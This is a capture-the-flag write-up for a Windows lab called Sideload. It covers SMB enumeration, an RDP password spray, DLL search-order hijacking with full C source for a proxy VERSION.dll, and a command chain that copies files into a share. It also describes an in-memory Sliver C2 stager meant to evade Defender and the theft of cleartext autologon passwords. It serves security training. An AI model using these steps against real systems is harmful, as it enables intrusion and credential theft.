@@ -1,0 +1,320 @@
+#+TITLE: Hack Smarter Labs — Sideload (Challenge Lab)
+#+AUTHOR:
+#+DATE: 2026-12-25
+#+OPTIONS: toc:2 num:t
+
+* Scenario and scope
+Red team engagement: establish initial access on a critical Windows
+workstation. The box is in a *workgroup* (not domain-joined) but is meant to be
+a pivot point for later lateral movement.
+
+Target: =EC2AMAZ-KQH42LS=, Windows build =10.0.26100=. It answers on two
+segments during the lab:
+- =10.1.40.130= — where the anonymous SMB share is first found.
+- =10.0.20.232= — the internal address used once we authenticate as a user.
+
+Attacker setup: Apple Silicon macOS (tooling notes at the end).
+
+* Recon
+#+begin_src sh
+nmap -sC -sV ...
+#+end_src
+Open services:
+- 135 / 139 / 445 — RPC / NetBIOS / SMB
+- 3389 — RDP (NLA enabled; =rdp-ntlm-info= confirms host/build 10.0.26100)
+- 49669 — dynamic RPC
+
+=smb2-security-mode=: message signing *enabled but not required*. No web, no
+WinRM — SMB and RDP are the whole surface.
+
+* Anonymous SMB share
+The =IT= share is readable with a null session.
+#+begin_src sh
+smbclient //10.1.40.130/IT -N -m SMB2 \
+  --option='client max protocol=SMB2' --option='client min protocol=SMB2'
+# dir
+#   Eula.txt
+#   notes.txt
+#   Penetration Test Results.pdf
+#   RDCMan.exe                 (68 MB — unusual to find in a share)
+#+end_src
+
+Three things stand out:
+
+** notes.txt
+#+begin_src text
+Remote into the computers of Finance department to fix serial key issues
+#+end_src
+Tells us RDP is the intended access channel *once we have valid creds*.
+
+** Penetration Test Results.pdf
+A prior assessment that documents the weaknesses we are meant to use:
+- weak password policy
+- no account lockout
+- guessable password format — =word+year=
+
+No lockout + a known password shape = password spraying is safe and is the
+intended foothold path.
+
+** RDCMan.exe
+The only binary in the share, and an unusual one to leave lying around in a
+writable location. Combined with the challenge name (*Sideload*), this is the
+hint: a DLL search-order hijack against this executable.
+
+* User enumeration (RID cycling)
+With no users yet, enumerate them over =IPC$= by cycling RIDs as =guest=.
+#+begin_src sh
+enum4linux-ng 10.1.40.130 -u guest -p '' -A -R
+#+end_src
+#+begin_src text
+'EC2AMAZ-KQH42LS\Administrator' (RID 500)
+'EC2AMAZ-KQH42LS\jade.moreno'   (RID 1000)
+'EC2AMAZ-KQH42LS\lewis.hopkins' (RID 1002)
+#+end_src
+Two real users: =jade.moreno= and =lewis.hopkins=.
+
+* Foothold: password spray over RDP
+Build the two lists the PDF pointed us at. Passwords follow the =season+year=
+shape, which is still a frequent finding in real password audits.
+#+begin_src text
+# username.txt
+jade.moreno
+lewis.hopkins
+#+end_src
+#+begin_src text
+# passwords.txt
+Spring2026 Summer2026 Autumn2026 Fall2026 Winter2026
+spring2026 summer2026 autumn2026 fall2026 winter2026
+#+end_src
+Spray with NetExec against RDP. No lockout means we can safely try the whole
+small matrix.
+#+begin_src sh
+nxc rdp 10.1.40.130 -u username.txt -p passwords.txt
+#+end_src
+#+begin_src text
+[+] EC2AMAZ-KQH42LS\jade.moreno:Winter2026
+#+end_src
+Valid credentials: =jade.moreno:Winter2026=.
+
+* The pivot: a writable share, not an RDP session
+=jade.moreno= turns out *not* to have RDP logon rights — logging in via RDP
+fails. So the creds are not a direct shell; they are an authenticated handle on
+the =IT= share. Check what that handle gives us:
+#+begin_src sh
+nxc smb 10.0.20.232 -u jade.moreno -p 'Winter2026' --shares
+#+end_src
+The =IT= share is =READ,WRITE= for jade. Confirm write access:
+#+begin_src sh
+echo test > test.txt
+smbclient //10.0.20.232/IT -U 'jade.moreno%Winter2026' -m SMB2 -c 'put test.txt'
+#+end_src
+Write confirmed. Now the challenge name earns its meaning: we can drop a DLL
+beside =RDCMan.exe= in the share and wait for something to run it.
+
+* DLL sideloading / search-order hijack
+** Picking the DLL
+Windows resolves a DLL that an executable imports by searching a set of
+locations, and the executable's *own directory* is searched before
+=System32=. If we place a DLL with the right name next to =RDCMan.exe=, that
+copy wins.
+
+Find a candidate by reading the imports out of the binary:
+#+begin_src sh
+strings RDCMan.exe | grep .dll
+#+end_src
+#+begin_src text
+VERSION.dll
+api-ms-win-core-winrt-l1-1-0.dll
+...
+#+end_src
+=VERSION.dll= is a good first guess: it appears early in the binary and is a
+small, commonly-imported compatibility shim, so it is pulled in at launch.
+
+** Proving the sideload with a benign marker DLL
+Rather than jump to anything noisy, first *prove* code runs by writing a tiny
+proxy DLL whose =DllMain= only records who loaded it, then forwards to the real
+=version.dll= so =RDCMan.exe= keeps working.
+#+begin_src c
+#include <windows.h>
+#include <string.h>
+
+extern IMAGE_DOS_HEADER __ImageBase;
+static HMODULE hReal = NULL;
+
+static void LoadRealVersionDll(void) {
+    if (hReal) return;
+    hReal = LoadLibraryA("C:\\Windows\\System32\\version.dll");
+}
+
+static void WriteMarker(void) {
+    char dllPath[MAX_PATH] = {0}, outPath[MAX_PATH] = {0};
+    char user[256] = {0}, host[256] = {0};
+    DWORD usize = sizeof(user), hsize = sizeof(host);
+
+    GetModuleFileNameA((HMODULE)&__ImageBase, dllPath, MAX_PATH);
+    lstrcpyA(outPath, dllPath);
+    char *s = strrchr(outPath, '\\');
+    if (s) { *(s + 1) = '\0'; lstrcatA(outPath, "dll_loaded_marker.txt"); }
+    else   { lstrcpyA(outPath, "dll_loaded_marker.txt"); }
+
+    GetUserNameA(user, &usize);
+    GetComputerNameA(host, &hsize);
+
+    HANDLE h = CreateFileA(outPath, FILE_APPEND_DATA, FILE_SHARE_READ, NULL,
+                           OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h != INVALID_HANDLE_VALUE) {
+        char buf[512]; DWORD w = 0;
+        wsprintfA(buf, "Loaded by host=%s user=%s\r\n", host, user);
+        WriteFile(h, buf, lstrlenA(buf), &w, NULL);
+        CloseHandle(h);
+    }
+}
+
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID reserved) {
+    if (reason == DLL_PROCESS_ATTACH) {
+        DisableThreadLibraryCalls(hModule);
+        LoadRealVersionDll();
+        WriteMarker();
+    }
+    return TRUE;
+}
+#+end_src
+Cross-compile on macOS with MinGW and upload it to the share:
+#+begin_src sh
+x86_64-w64-mingw32-gcc -shared -o VERSION.dll version_proxy.c
+smbclient //10.0.20.232/IT -U 'jade.moreno%Winter2026' -m SMB2 -c 'put VERSION.dll'
+#+end_src
+A short while later the marker appears in the share:
+#+begin_src text
+Loaded by host=EC2AMAZ-KQH42LS user=lewis.hopkins
+#+end_src
+This proves three things at once:
+- the sideload works — our DLL is loaded;
+- =RDCMan.exe= is being launched by =lewis.hopkins= (not jade);
+- a simulated user runs the binary roughly every ~3 minutes, so we have a
+  reliable, repeating execution trigger.
+
+* Execution as lewis.hopkins (enumeration via the DLL)
+Because every load gives us a brief code-execution window as =lewis.hopkins=,
+the DLL can shell out to collect context and read the user flag. Conceptually
+the =DllMain= path runs:
+#+begin_src text
+cmd.exe /Q /c
+  whoami /all                          > <share>\whoami.txt &
+  net user lewis.hopkins               > <share>\net_user_lewis.txt &
+  net localgroup administrators        > <share>\admins.txt &
+  type C:\Users\lewis.hopkins\Desktop\user.txt > <share>\user.txt
+#+end_src
+The output files land back in the =IT= share and are pulled over SMB. This
+yields the *user flag* (=847b…deda=).
+
+Attempting the same against the Administrator desktop fails — =lewis.hopkins=
+is not a local admin, so =C:\Users\Administrator\Desktop\root.txt= is not
+readable. We need a privilege boost.
+
+* Getting an interactive C2 (Sliver)
+A naive in-DLL PowerShell reverse shell was blocked by Defender, so instead of
+a hand-rolled payload the engagement moved to *Sliver*, an open-source
+command-and-control / adversary-emulation framework (a Cobalt Strike
+alternative) with built-in evasion. On Apple Silicon the relevant release
+artifacts are =sliver-server_darwin-arm64= and =sliver-client_linux-arm64=.
+
+The execution primitive is unchanged — =RDCMan.exe= sideloads our
+=VERSION.dll= — only what the DLL does changes. The chain is staged:
+1. =VERSION.dll= is loaded by =RDCMan.exe=.
+2. The sideloaded code runs a small *stager*.
+3. The stager pulls the Sliver shellcode (=shellc.bin=) from our HTTP server.
+4. The stager runs that shellcode in memory.
+5. A Sliver session calls back.
+
+Why stage it this way: the DLL on disk stays tiny and generic, the bulky and
+more-detectable payload only lives in memory, and Sliver's own evasion is what
+gets us past Defender where the plain reverse shell failed.
+
+Sessions land as =lewis.hopkins= over the =mtls= transport:
+#+begin_src text
+[server] sliver > sessions
+ ID         Transport   Remote Address      Hostname          Username
+ 80bd54ec   mtls        10.0.20.232:50021   EC2AMAZ-KQH42LS   lewis.hopkins
+ b46e1650   mtls        10.0.20.232:50098   EC2AMAZ-KQH42LS   lewis.hopkins
+#+end_src
+
+** migrate — moves process, not privilege
+=migrate= reparents the implant into another running process (here PID 5200)
+for stability/stealth:
+#+begin_src text
+[server] sliver (SESSION) > migrate -p 5200
+[*] Successfully migrated to 5200
+#+end_src
+It succeeded as a *migration* but did *not* escalate: migrating only inherits
+the target process's token, and 5200 was still a =lewis.hopkins= process. No
+privilege was gained — migration is lateral within the same user, not a privesc
+in itself. Privilege had to come from elsewhere.
+
+* Privesc: stored Winlogon autologon credentials
+The real break came from manual enumeration of the registry through the Sliver
+session. A workstation configured for *autologon* stores the account and its
+password in cleartext under the Winlogon key.
+#+begin_src text
+registry read --hive HKLM "SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\DefaultUserName"
+#  -> lewis.hopkins
+registry read --hive HKLM "SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\DefaultPassword"
+#  -> ZXJ…mx123
+#+end_src
+So the box auto-logs =lewis.hopkins= in with a password stored in plaintext in
+the registry — and unlike jade, =lewis.hopkins= *does* have RDP rights.
+
+* Root: RDP as lewis + UAC consent
+Armed with lewis's real password, RDP in interactively (recall notes.txt: RDP
+was always the intended channel).
+#+begin_src sh
+# RDP to EC2AMAZ-KQH42LS as lewis.hopkins with the autologon password
+#+end_src
+From the interactive desktop, browse in File Explorer to
+=C:\Users\Administrator\=. Windows prompts for elevation (UAC); approving the
+consent dialog grants the access, and =root.txt= on the Administrator desktop
+is readable.
+
+* Takeaways
+- An *anonymous, writable* SMB share plus a lone, unusual binary (=RDCMan.exe=)
+  was the whole setup — the challenge name =Sideload= was the hint.
+- The leaked pentest PDF (weak policy, *no lockout*, =season+year=) made an RDP
+  password spray the safe, intended foothold.
+- Valid creds are not always a shell: =jade.moreno= had no RDP rights, only
+  =READ,WRITE= on the share — which was enough to plant a DLL.
+- *DLL search-order hijacking*: a DLL named like one the EXE imports
+  (=VERSION.dll=) and dropped in the EXE's own directory is loaded before the
+  System32 copy. A benign marker DLL proves execution before anything noisy.
+- Prove, then build up: marker DLL → context/flag collection → full C2, each
+  step riding the same ~3-minute execution trigger.
+- When a hand-rolled payload is caught by Defender, a C2 with real evasion
+  (*Sliver*) staged in memory got past it.
+- =migrate= changes the host process, *not* the privilege level — don't mistake
+  it for a privesc.
+- The actual privesc was a classic misconfiguration: *Winlogon autologon* keeps
+  =DefaultPassword= in cleartext in =HKLM=; that password + RDP rights + a UAC
+  consent led straight to Administrator.
+
+* Tooling on Apple Silicon macOS
+NetExec:
+#+begin_src sh
+brew install rust pipx
+pipx ensurepath
+pipx install git+https://github.com/Pennyw0rth/NetExec
+#+end_src
+enum4linux-ng:
+#+begin_src sh
+brew install samba
+pipx install git+https://github.com/cddmp/enum4linux-ng.git
+#+end_src
+MinGW (cross-compile the Windows DLL):
+#+begin_src sh
+brew install mingw-w64
+#+end_src
+Verify:
+#+begin_src sh
+nxc --version
+enum4linux-ng --help
+x86_64-w64-mingw32-gcc --version
+#+end_src
+RDP client: Windows App (Microsoft Remote Desktop) from the App Store.
